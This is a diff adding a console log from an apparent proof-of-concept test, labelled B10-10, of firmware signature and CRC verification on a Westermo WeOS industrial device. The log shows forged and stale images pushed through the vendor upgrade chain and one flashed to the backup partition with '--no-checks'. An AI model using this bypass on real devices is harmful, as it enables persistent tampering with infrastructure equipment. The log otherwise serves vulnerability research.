@@ -1,0 +1,154 @@
+Please press Enter to activate this console.=== B10-10 PoC [0] environment ===
+Tue Dec 29 03:07:56 UTC 2026
+4.19.58-582
+dev:    size   erasesize  name
+mtd0: 000c0000 00040000 "Barebox"
+mtd1: 00040000 00040000 "BareboxEnv"
+mtd2: 03800000 00040000 "Linux_main"
+mtd3: 03800000 00040000 "Linux_backup"
+mtd4: 00f00000 00040000 "Config"
+active root: /dev/mtdblock2 / squashfs ro,relatime 0 0
+platform: family=Dagger product=Standard
+dd949dbf09a91fef463906ac540690ac3c571ce08e401217695823e1df267a98  forged.bin
+65dae24b68e4f14cf88032a7ae54f146d61255d86267f8b89245201428e78618  stale.bin
+654bf9f4e309a2cef5c590d34fee57ef51ec4a9564ac5d1355de3cbcfcfecfc7  B10-10.pkg
+34f50c32c7405973d4de7d9261b82a6381c4e4ad9028c7059d085a1900878767  orig.bin
+od: invalid option -- 'A'
+BusyBox v1.29.2 (2021-02-02 10:17:18 CET) multi-call binary.
+Usage: od [-aBbcDdeFfHhIiLlOovXx] [FILE]
+Print FILE (or stdin) unambiguously, as octal bytes by default
+postfix sha1 stored in forged.bin: 
+od: invalid option -- 'A'
+BusyBox v1.29.2 (2021-02-02 10:17:18 CET) multi-call binary.
+Usage: od [-aBbcDdeFfHhIiLlOovXx] [FILE]
+Print FILE (or stdin) unambiguously, as octal bytes by default
+postfix sha1 stored in stale.bin : 
+=== B10-10 PoC [1] vendor verifier: chkimg -d <image> /dev/mtd3 (Linux_backup) ===
+--- chkimg -d /tmp/poc/orig.bin /dev/mtd3
+mtd_verify_image: Failed querying size of MTD partition Linux_backup
+rc=54
+--- chkimg -d /tmp/poc/forged.bin /dev/mtd3
+mtd_verify_image: Failed querying size of MTD partition Linux_backup
+rc=54
+--- chkimg -d /tmp/poc/stale.bin /dev/mtd3
+mtd_verify_image: Failed querying size of MTD partition Linux_backup
+rc=54
+--- syslog (chkimg / mtd_verify_image) ---
+Dec 29 03:08:09 envoy-12-34-50 chkimg[1322]: mtd_verify_image: Failed querying size of MTD partition Linux_backup
+Dec 29 03:08:09 envoy-12-34-50 chkimg[1323]: mtd_verify_image: Failed querying size of MTD partition Linux_backup
+Dec 29 03:08:09 envoy-12-34-50 chkimg[1324]: mtd_verify_image: Failed querying size of MTD partition Linux_backup
+=== B10-10 PoC [2] negative control: stale digest, normal checks -> must be refused ===
+34f50c32c7405973d4de7d9261b82a6381c4e4ad9028c7059d085a1900878767  mtdblock3[0:orig size] (before)
+   Type: SquashFS
+ERROR: Failed to create temporary directory '/upgrade/squash': Read-only file system
+Failed verifying signature!
+Re-enabling auxiliary services.
+rc=44
+34f50c32c7405973d4de7d9261b82a6381c4e4ad9028c7059d085a1900878767  mtdblock3[0:orig size] (after) 
+=== B10-10 PoC [3] full vendor chain on attacker .pkg: upgrade -b -R Linux_backup /tmp/poc/B10-10.pkg ===
+(pkg-filter -> mtd_verify_image -> dpkg -i -> vendor postinst -> upgrade -P -> mtd_program_flash)
+Disabling auxiliary services.
+Available RAM: 476 MB
+Unpacking WeOS (from /upgrade/download)...
+Setting up WeOS (5.8.2-1)...
+find: /upgrade/Dagger/Standard/WeOS-*.bin: No such file or directory
+WeOS Flash Upgrade Tool
+--------------------------------------------------------------------------------
+Usage: upgrade [-bfkluns] [-r mtd-device] [-R mtd-label] [server] <image>
+ -f, --filtered                File has been filtered (HTTP upload)
+                               Silently ignored if no server is given
+ -n, --no-checks               Disable image validation, CRC calculation etc.
+ -r, --mtd-device </dev/mtdN>  MTD device node to flash
+ -R, --mtd-label  <Label>      MTD Label to flash, see /proc/mtd for list
+ -D, --debug                   Enable debug mode, for developers only
+ -q, --quiet                   Disable non-parse:able output, like progress bars
+ -P, --postinst                Enable postinst mode
+ -L, --logfile FILE            Redirect stdout + stderr output to FILE
+ [server]                      Optional server address, for netflash compat.
+ <image>                       Image file name, or URL to flash
+--------------------------------------------------------------------------------
+The following options are accepted and ignored for netflash compatibility:
+ -b, --no-reboot               Do not reboot
+ -k, -K, --no-kill             Do not kill processes
+ -l, -u, --lock, --unlock      Lock/Unlock flash
+ -s, --stop-at-end             Stop flash/erase at end
+ -X arg                        Bootloader check
+ -O arg                        Device tree check
+ -S arg                        Flash ID check
+--------------------------------------------------------------------------------
+Copyright (C) 2013-2018  Westermo Teleindustri AB
+dpkg: postinst failed, exit code 32512
+Re-enabling auxiliary services.
+rc=0
+ls: /upgrade/Dagger/Standard: No such file or directory
+/upgrade:
+drwxr-xr-x    2 admin    admin            3 Feb  2  2021 .
+drwxrwxrwx   24 admin    admin          337 Feb  2  2021 ..
+fa938af05ce383e6e76c78edb8f9586dc3fa42a3caa79acfd4ba0f7765b4f68c  mtdblock3[0:forged size] (readback)
+dd949dbf09a91fef463906ac540690ac3c571ce08e401217695823e1df267a98  forged.bin
+mount rc=0
+--- planted file inside the flashed Linux_backup image:
+cat: can't open '/mnt/poc/boot/POC-B10-10.txt': No such file or directory
+--- signature files inside the flashed image:
+family=Dagger product=Standard
+=== B10-10 PoC [4] --no-checks bypass: stale digest, upgrade -P -b -n ===
+   Type: SquashFS
+   Size: OK
+    CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+User requested --no-checks, will ignore error checks.
+ERROR: Failed querying device-tree:boot_partition
+Flashing /dev/mtd3 ...
+  0% | [>                                                                   ]  1% / [>                                                                   ]  2% - [=>                                                                  ]  4% \ [==>                                                                 ]  5% | [===>                                                                ]  6% / [====>                                                               ]  8% - [=====>                                                              ]  9% \ [======>                                                             ] 10% | [======>                                                             ] 12% / [========>                                                           ] 13% - [========>                                                           ] 14% \ [=========>                                                          ] 16% | [==========>                                                         ] 17% / [===========>                                                        ] 18% - [============>                                                       ] 20% \ [=============>                                                      ] 21% | [==============>                                                     ] 22% / [==============>                                                     ] 24% - [================>                                                   ] 25% \ [=================>                                                  ] 26% | [=================>                                                  ] 28% / [===================>                                                ] 29% - [===================>                                                ] 30% \ [====================>                                               ] 32% | [=====================>                                              ] 33% / [======================>                                             ] 34% - [=======================>                                            ] 36% \ [========================>                                           ] 37% | [=========================>                                          ] 38% / [=========================>                                          ] 40% - [===========================>                                        ] 41% \ [===========================>                                        ] 42% | [============================>                                       ] 44% / [=============================>                                      ] 45% - [==============================>                                     ] 46% \ [===============================>                                    ] 48% | [================================>                                   ] 49% / [=================================>                                  ] 50% - [==================================>                                 ] 52% \ [===================================>                                ] 53% | [====================================>                               ] 54% / [====================================>                               ] 56% - [======================================>                             ] 57% \ [======================================>                             ] 58% | [=======================================>                            ] 60% / [========================================>                           ] 61% - [=========================================>                          ] 62% \ [==========================================>                         ] 64% | [===========================================>                        ] 65% / [============================================>                       ] 66% - [============================================>                       ] 68% \ [==============================================>                     ] 69% | [==============================================>                     ] 70% / [===============================================>                    ] 72% - [================================================>                   ] 73% \ [=================================================>                  ] 74% | [==================================================>                 ] 76% / [===================================================>                ] 77% - [====================================================>               ] 78% \ [=====================================================>              ] 80% | [======================================================>             ] 81% / [=======================================================>            ] 82% - [=======================================================>            ] 84% \ [=========================================================>          ] 85% | [=========================================================>          ] 86% / [==========================================================>         ] 88% - [===========================================================>        ] 89% \ [============================================================>       ] 90% | [=============================================================>      ] 92% / [==============================================================>     ] 93% - [===============================================================>    ] 94% \ [===============================================================>    ] 96% | [=================================================================>  ] 97% / [=================================================================>  ] 98% - [==================================================================> ]100% \ [====================================================================]
+Done.
+Re-enabling auxiliary services.
+rc=0
+a8b4c263f60602b3598595aad33e1ed98f16f664fab370618483d08d0a7ff293  mtdblock3[0:stale size] (readback)
+65dae24b68e4f14cf88032a7ae54f146d61255d86267f8b89245201428e78618  stale.bin
+=== B10-10 PoC [5] upgrade log tail ===
+Dec 29 03:07:30 envoy-12-34-50 finit[1]: Starting zcip:vlan1, PID: 1158
+Dec 29 03:07:33 envoy-12-34-50 finit[1]: Starting netd:1, PID: 1189
+Dec 29 03:07:52 envoy-12-34-50 mtd-chksum[1118]: MTD secondary CRC OK
+Dec 29 03:07:52 envoy-12-34-50 mtd-chksum[1116]: MTD primary CRC OK
+Dec 29 03:08:09 envoy-12-34-50 chkimg[1322]: mtd_verify_image: Failed querying size of MTD partition Linux_backup
+Dec 29 03:08:09 envoy-12-34-50 chkimg[1323]: mtd_verify_image: Failed querying size of MTD partition Linux_backup
+Dec 29 03:08:09 envoy-12-34-50 chkimg[1324]: mtd_verify_image: Failed querying size of MTD partition Linux_backup
+Dec 29 03:08:12 envoy-12-34-50 upgrade[1332]: Entering maintenance mode for upgrade to /tmp/poc/stale.bin ...
+Dec 29 03:08:12 envoy-12-34-50 upgrade[1332]:    Type: SquashFS
+Dec 29 03:08:12 envoy-12-34-50 upgrade[1332]: ERROR: Failed to create temporary directory '/upgrade/squash': Read-only file system
+Dec 29 03:08:12 envoy-12-34-50 upgrade[1332]: Exiting maintenance mode for upgrade
+Dec 29 03:08:12 envoy-12-34-50 upgrade[1332]: Re-enabling auxiliary services.
+Dec 29 03:08:14 envoy-12-34-50 upgrade[1339]: Entering maintenance mode for upgrade to /tmp/poc/B10-10.pkg ...
+Dec 29 03:08:14 envoy-12-34-50 upgrade[1339]: Disabling auxiliary services.
+Dec 29 03:08:14 envoy-12-34-50 finit[1]: Stopping dnsmasq:1, PID: 1144, sending SIGTERM...
+Dec 29 03:08:14 envoy-12-34-50 finit[1]: Stopping lldpd:1, PID: 1147, sending SIGTERM...
+Dec 29 03:08:14 envoy-12-34-50 finit[1]: Stopping ntpd.sh:1, PID: 1151, sending SIGTERM...
+Dec 29 03:08:14 envoy-12-34-50 finit[1]: Stopping snmpd:1, PID: 1152, sending SIGTERM...
+Dec 29 03:08:14 envoy-12-34-50 finit[1]: Stopping snmpsubagent:1, PID: 1153, sending SIGTERM...
+Dec 29 03:08:14 envoy-12-34-50 finit[1]: Stopping ssdpd:1, PID: 1154, sending SIGTERM...
+Dec 29 03:08:15 envoy-12-34-50 upgrade[1339]: Available RAM: 476 MB
+Dec 29 03:08:18 envoy-12-34-50 upgrade[1339]: Exiting maintenance mode for upgrade
+Dec 29 03:08:18 envoy-12-34-50 upgrade[1339]: Re-enabling auxiliary services.
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting gen-ssh-keys.sh:1, PID: 1362
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting mtd-chksum:1, PID: 1363
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting mtd-chksum:2, PID: 1364
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting verify-ssh-keys.sh:1, PID: 1361
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting dnsmasq:1, PID: 1365
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting lldpd:1, PID: 1366
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting ntpd.sh:1, PID: 1367
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting snmpd:1, PID: 1368
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting snmpsubagent:1, PID: 1369
+Dec 29 03:08:18 envoy-12-34-50 finit[1]: Starting ssdpd:1, PID: 1370
+Dec 29 03:08:18 envoy-12-34-50 mtd-chksum[1364]: Starting background CRC check of MTD: secondary
+Dec 29 03:08:18 envoy-12-34-50 mtd-chksum[1363]: Starting background CRC check of MTD: primary
+Dec 29 03:08:23 envoy-12-34-50 upgrade[1398]: Entering maintenance mode for upgrade to /tmp/poc/stale.bin ...
+Dec 29 03:08:23 envoy-12-34-50 upgrade[1398]:    Type: SquashFS
+Dec 29 03:08:23 envoy-12-34-50 upgrade[1398]:    Size: OK
+Dec 29 03:08:23 envoy-12-34-50 upgrade[1398]:     CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+Dec 29 03:08:23 envoy-12-34-50 upgrade[1398]: User requested --no-checks, will ignore error checks.
+Dec 29 03:08:23 envoy-12-34-50 upgrade[1398]: ERROR: Failed querying device-tree:boot_partition
+Dec 29 03:08:23 envoy-12-34-50 upgrade[1398]:  Flashing /dev/mtd3 ... 
+Dec 29 03:08:25 envoy-12-34-50 upgrade[1398]:  Done.
+Dec 29 03:08:25 envoy-12-34-50 upgrade[1398]: Exiting maintenance mode for upgrade
+Dec 29 03:08:25 envoy-12-34-50 upgrade[1398]: Re-enabling auxiliary services.
+upgrade.err: 256
+=== B10-10 POC DONE ===
